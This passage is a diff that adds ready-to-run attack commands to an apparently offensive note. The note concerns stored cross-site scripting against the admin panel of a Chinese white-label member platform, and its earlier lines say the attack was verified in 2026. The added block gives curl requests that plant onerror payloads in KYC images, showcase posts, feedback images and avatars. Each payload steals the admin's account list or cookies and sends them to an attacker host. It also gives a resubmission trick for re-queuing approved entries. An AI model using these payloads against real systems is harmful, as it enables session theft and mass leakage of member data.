@@ -19,6 +19,43 @@ Verified 2026-11 on a CN white-label member platform: the admin panel rendered a
 - **Feedback**: create with an `images` array; also queued.
 - **Member avatar**: `/api/account/update` with `avatar`; the admin member list/detail renders it as an image.
 
+## 可直接复制跑的四条投递
+
+```bash
+H='https://<host>'
+TOK='<会员 token>'
+JS='fetch("/api/account/list?page=1&size=100").then(r=>r.text()).then(t=>fetch("http://<自己>/c",{method:"POST",body:t}))'
+P="http://x/\" onerror=\"${JS}\" x=\""
+
+# 1) KYC 三图字段收任意字符串（card_front/card_back/hand_hold_pic）
+curl -sk -X POST "$H/api/client/mine/creatIdCard" -H "Authorization: $TOK" \
+  -H 'Content-Type: application/json' \
+  -d "{\"cardFront\":\"$P\",\"cardBack\":\"$P\",\"handHoldPic\":\"$P\",
+      \"realName\":\"<名>\",\"idCard\":\"<号>\",\"status\":2}"
+
+# 2) 风采 status:3 → 直接落审核队列，正文按富 HTML 渲染
+curl -sk -X POST "$H/api/client/showcase/create" -H "Authorization: $TOK" \
+  -H 'Content-Type: application/json' \
+  -d '{"content":"<img src=x onerror='"$JS"'>","status":3}'
+
+# 3) 反馈 images 数组逐项当 img src 渲染
+curl -sk -X POST "$H/api/client/feedback/create" -H "Authorization: $TOK" \
+  -H 'Content-Type: application/json' \
+  -d "{\"content\":\"x\",\"images\":[\"$P\"]}"
+
+# 4) 会员头像（后台会员列表/详情按 <img src> 渲染）
+curl -sk -X POST "$H/api/client/mine/updateCustomerAvatar" -H "Authorization: $TOK" \
+  -H 'Content-Type: application/json' -d "{\"avatar\":\"$P\"}"
+
+# 5) 重提绕过：已审核通过(auth_status=3)的再提交会把状态压回 2 重新排队
+#    重复第 1 条即可；提交后查 /api/client/mine 看 auth_status 是否 3 → 2
+
+# 6) 纯信标形态（不依赖 JS 执行，只要求 admin 浏览器能发请求）
+#    <img src="http://<自己>/c?d=document.cookie">        # cookie
+#    <img src="http://<自己>/c?u=location.href">          # 当前后台 URL
+#    同源 fetch 能直接拿 /api/account/list（admin cookie 自带）
+```
+
 ## Payload shape
 - `<img src="${v}">` context -> attribute injection: `http://x/" onerror="<js>" x="`
 - v-html context -> `<img src=x onerror="<js>">` or `<svg/onload="<js>">`
